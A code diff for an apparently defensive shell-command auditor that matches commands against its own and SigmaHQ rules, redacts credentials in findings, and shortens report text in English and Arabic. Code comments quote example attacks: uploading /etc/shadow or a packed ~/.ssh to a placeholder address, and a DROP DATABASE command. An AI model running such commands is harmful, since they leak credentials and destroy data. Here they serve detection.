@@ -27,6 +27,7 @@ No third-party dependencies. Python 3.8+.
 """
 
 import argparse
+import bisect
 import functools
 import json
 import re
@@ -35,16 +36,16 @@ from dataclasses import dataclass, field
 from pathlib import Path
 
 if __package__:
-    from .command_actions import LEVELS, match_actions
+    from .command_actions import LEVELS, match_actions, match_programs
     from .command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
     from .linear_patterns import Steps
-    from .redaction import credential_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
+    from .redaction import credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
     from .report_io import safe_console, tool_version
 else:
-    from command_actions import LEVELS, match_actions
+    from command_actions import LEVELS, match_actions, match_programs
     from command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
     from linear_patterns import Steps
-    from redaction import credential_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
+    from redaction import credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
     from report_io import safe_console, tool_version
 
 SYSTEMS = ("linux", "macos", "windows")
@@ -215,12 +216,12 @@ def match_rules(command, programs, system, shell, rules=None):
             if rule["system"] == family and any(rule_matches(rule, event) for event in seen)]
 
 
-def matched_program(rule, command, programs, system, shell):
-    """The first started program that an open rule matches by itself, or None."""
+def matched_programs(rule, command, programs, system, shell):
+    """The started programs that an open rule matches by themselves."""
     alone = [(event["program"], event) for event in events(command, programs, system, shell) if "program" in event]
     if shell == "powershell":  # a rule about a script can be about one line of it
         alone += [(program, {"ScriptBlockText": (program.raw.lower(), program.raw)}) for program in programs]
-    return next((program for program, event in alone if rule_matches(rule, event)), None)
+    return list({id(program): program for program, event in alone if rule_matches(rule, event)}.values())
 
 
 # --- The check ----------------------------------------------------------------
@@ -253,10 +254,14 @@ def _short(word, size):
     return "".join(parts)
 
 
+def _is_address(match):
+    """A host that stands alone looks like "notes.txt", and does not count."""
+    return "://" in match.group() or match.group()[-1].isdigit() or match.string[match.start() - 1:match.start()] == "@"
+
+
 def _addresses(text):
-    """The end of every address, which says where something goes. A host that stands alone looks like "notes.txt", and does not count."""
-    found = ((match.group(), text[match.start() - 1:match.start()]) for match in _DESTINATION.finditer(text))
-    return {address[-40:] for address, before in found if "://" in address or address[-1].isdigit() or before == "@"}
+    """The end of every address, which says where something goes."""
+    return {match.group()[-40:] for match in _DESTINATION.finditer(text) if _is_address(match)}
 
 
 def _shown(words, limit=200):
@@ -309,6 +314,41 @@ def _as_few_as_possible(values, enough, tries=40):
             few, many = (few, middle) if enough(needed + values[:middle]) else (middle, many)
         needed, values, tries = [*needed, values[many - 1]], values[:many - 1], tries - 1
     return needed if tries > 0 else needed + values
+
+
+def _around_reason(text, says_why, limit=200):
+    """The beginning of a long text and the pieces that a finding needs, or None. They can stand in the middle of a long word."""
+    pieces, places = re.findall(r"\s*\S{1,40}", text), [0]
+    for piece in pieces:
+        places.append(places[-1] + len(piece))
+    head = range(bisect.bisect_right(places, limit // 2) - 1)
+
+    def together(numbers):
+        parts, before = [], -1
+        for number in sorted({*head, *numbers}):
+            gap = " " * pieces[number][:1].isspace() + "\u2026"
+            parts += [gap * (number > before + 1), pieces[number]]
+            before = number
+        return "".join(parts) + " \u2026" * (before + 1 < len(pieces))
+
+    def enough(numbers):
+        return says_why(together(numbers))
+
+    # First a window around the reason, by halves, because that reads no part of the text many times.
+    first, last, found = len(head), len(pieces), True
+    while last - first > 4 and found:
+        half = (last - first + 1) // 2
+        found = [start for start in (first, last - half, (first + last - half) // 2) if enough(range(start, start + half))][:1]
+        first, last = (found[0], found[0] + half) if found else (first, last)
+    if places[last] - places[first] > 20_000:
+        return None
+    needed = set(_as_few_as_possible(list(range(first, last)), enough))
+    for near in [number + step * side for step in range(1, 9) for number in sorted(needed) for side in (1, -1)]:  # what stands next to it
+        if 0 <= near < len(pieces) and len(together(needed | {near})) <= limit:
+            needed.add(near)
+    addresses = {bisect.bisect_right(places, place) - 1 for match in _DESTINATION.finditer(text) if _is_address(match)
+                 for place in (match.start(), max(match.end() - 40, match.start()), match.end() - 1)}
+    return next((found for found in (together(needed | addresses), together(needed)) if len(found) <= 2 * limit and says_why(found)), None)
 
 
 def _plain(program, secrets=()):
@@ -403,52 +443,92 @@ def check_command(command, system=None, shell=None):
             return (), ()
         return started, {rule["id"] for rule, _ in match_actions(text, started)}
 
-    def brief(words, says_why=bool):
-        """The words as a short text. A longer one is better than one without the reason, or without an address that the data could go to."""
+    def brief(words, says_why=None):
+        """(The words as a short text, whether something is missing, whether the reason is still in it).
+
+        A longer text is better than one without the reason, or without an address that the data could go to.
+        The last answer is None when nobody can tell.
+        """
         full = cut(words, sum(map(len, words)))
         if cut(words) == full:
-            return full
-        texts = [cut(words, limit) for limit in (200, 400, 800, 1600)]
-        texts = list(filter(says_why, texts)) or texts
-        return next((text for text in texts if _addresses(full) <= _addresses(text)), texts[0])
+            return full, False, True
+        best, can_tell = None, None
+        for limit in (200, 400, 0, 800, 1600):
+            if limit:
+                text = cut(words, limit)
+            elif best is None and says_why:
+                can_tell = says_why(full)
+                text = _around_reason(full, says_why) if can_tell else None
+            if text and (says_why is None or says_why(text)):
+                best = best or text
+                if _addresses(full) <= _addresses(text):
+                    return text, True, says_why and True
+        return best or cut(words), True, True if best and says_why else False if can_tell else None
 
     def show(rule, program=None):
-        """What one finding is about, short and without credentials, but with the reason for the finding."""
+        """What one finding is about, short and without credentials, but with the reason for the finding: one or two texts, see brief()."""
         def says_why(words):
-            text, reader = "".join(words), program.shell if program else shell
+            text, reader = "".join(words).replace("****", "____"), program.shell if program else shell  # a star stands for any file
             started, found = read(text, reader)
             return rule["id"] in found or "when" in rule and bool(match_rules(text, started, system, reader, [rule]))
 
-        def without(visible=()):
-            visible = frozenset(visible)
-            inside = {word for value in visible for word in value.split() if is_like_a_password(word)}
-            return hide(parts(program, secrets - visible), known - visible | inside, visible)
+        def without(chosen=()):
+            """The words with "****" for every credential. ``chosen``: (value, whether it stays even in the place of a password)."""
+            placed = frozenset(value for value, in_place in chosen if in_place)
+            visible = frozenset(value for value, in_place in chosen if not in_place)
+            inside = {word for value in visible | placed for word in value.split() if is_like_a_password(word)}
+            return hide(parts(program, secrets - visible), known - visible - placed | inside, visible | placed, placed)
 
         words = without()
-        # Some values are hidden only because they are repeated, or stand for a variable. One that reads like a part of
-        # a command comes back when it is the reason: "TOKEN='DROP DATABASE x'; mysql -e \"$TOKEN\" $PASSWORD".
-        wording = sorted((value for value in known | secrets if re.search(r"\s|\$\{", value) or not is_particular(value)), key=lambda value: (" " not in value, value))
-        if without(wording) != words and says_why(without(wording)) and not says_why(words):
-            words = without(_as_few_as_possible(wording, lambda visible: says_why(without(visible))))
-        return brief(words, says_why)
+        if "****" in "".join(words) and not says_why(words):
+            # Some values are hidden only because they are repeated, or stand for a variable. Others stand in the place of a
+            # password. One that reads like a part of a command comes back when it is the reason, and the others stay hidden:
+            # "TOKEN='DROP DATABASE x'; mysql -e \"$TOKEN\" $PASSWORD", and "curl -F token=@/etc/shadow ADDRESS".
+            wording = {value for value in known | secrets if re.search(r"\s|\$\{", value) or not is_particular(value)}
+            values = [(value, False) for value in sorted(wording, key=lambda value: (" " not in value, value))]
+            values += [(value, True) for value in sorted(doubtful_values(parts(program, frozenset())))]
+            if says_why(without(values)):
+                words = without(_as_few_as_possible(values, lambda chosen: says_why(without(chosen))))
+        found = [brief(words, says_why)]
+        if program and not says_why(words):  # it takes more than this program: "tar cf a ~/.ssh; curl -T a ADDRESS"
+            together = hide(whole if program.parent is None else (program.source,), known)
+            if says_why(together):
+                found.append(brief(together, says_why))
+                found[0] = (*found[0][:2], found[1][2])
+        return found
+
+    def texts(rule, about):
+        """The fields of a finding that show the command: one text for every program that the finding is about, as far as they fit in."""
+        shown = {}
+        for number, program in enumerate(about or [None]):
+            if len(shown) == 10 or number == 40:
+                break
+            for text, *more in show(rule, program):
+                shown.setdefault(text, more)
+        else:
+            number += 1
+        reasons = {reason for _, reason in shown.values()}
+        return {"command": next(iter(shown)), "also": list(shown)[1:], "left_out": len(about or [None]) - number, "shortened": any(is_short for is_short, _ in shown.values()),
+                "reason_shown": False if False in reasons else None if None in reasons else True}
 
     if findings:
-        findings[0]["command"] = brief(hide(whole, known)) or "\u2026"
-    for rule, program in match_actions(command, programs):
+        text, is_short, reason = brief(hide(whole, known))
+        findings[0].update(command=text or "\u2026", also=[], left_out=0, shortened=is_short, reason_shown=reason)
+    for rule, about in match_programs(command, programs):
         findings.append({
             **{name: rule[name] for name in ("id", "level", "title", "title_ar", "detail", "detail_ar")},
-            "command": show(rule, program), "source": "prompt-injection-auditor",
-            "hidden": bool(program and program.hidden)})
+            **texts(rule, about), "source": "prompt-injection-auditor",
+            "hidden": bool(about and about[0].hidden)})
     for rule in match_rules(command, programs, system, shell):
         # An open rule is about the whole command. Of a long one, the report shows the program that the rule is about.
-        program = matched_program(rule, command, programs, system, shell) if "\u2026" in cut(hide(whole, known)) else None
+        about = matched_programs(rule, command, programs, system, shell) if "\u2026" in cut(hide(whole, known)) else []
         goals = [GOALS[goal] for goal in rule["goals"] if goal in GOALS]
         findings.append({
             "id": rule["id"], "level": rule["level"], "title": rule["title"],
             "title_ar": "قاعدة SigmaHQ: " + "، و".join(arabic for _, arabic in goals) if goals else "قاعدة SigmaHQ",
             "detail": "Known from attacks: " + ", ".join(english for english, _ in goals) + "." if goals else "Known from attacks.",
             "detail_ar": "أسلوب معروف من هجمات سابقة.",
-            "command": show(rule, program), "source": "SigmaHQ", "author": rule["author"], "url": rule["url"], "hidden": False})
+            **texts(rule, about), "source": "SigmaHQ", "author": rule["author"], "url": rule["url"], "hidden": False})
     findings.sort(key=lambda finding: -LEVELS.index(finding["level"]))
     return CommandResult(findings[0]["level"] if findings else "none", findings, programs)
 
@@ -461,12 +541,21 @@ def _print_report(result, language):
         print(text)
 
 
+# What the report says when it does not show everything
+_LEFT_OUT = {"en": "(and {} more)", "ar": "(وغيرها، وعددها {})"}
+_SHORTENED = {"en": "(shortened: \u2026 stands where something is missing)", "ar": "(نص مختصر: تظهر \u2026 مكان الجزء المحذوف)"}
+_NO_REASON = {"en": "(shortened: the part that this is about is missing)", "ar": "(نص مختصر: لا يظهر فيه الجزء الذي يخص هذا التنبيه)"}
+
+
 def findings_text(result, language="en"):
     """One short paragraph per finding, in English ("en") or Arabic ("ar")."""
     lines = []
     for finding in result.findings:
         title, detail = (finding["title"], finding["detail"]) if language == "en" else (finding["title_ar"], finding["detail_ar"])
-        text = f"[{finding['level']}] {title}\n    {detail}\n    {finding['command']}\n    {finding['id']}"
+        shown = [finding["command"], *finding["also"]]
+        shown += [_LEFT_OUT[language].format(finding["left_out"])] if finding["left_out"] else []
+        shown += [(_NO_REASON if finding["reason_shown"] is False else _SHORTENED)[language]] if finding["shortened"] else []
+        text = "\n    ".join((f"[{finding['level']}] {title}", detail, *shown, finding["id"]))
         if finding.get("author"):
             text += f", rule by {finding['author']}, {finding['url']}"
         lines.append(text)
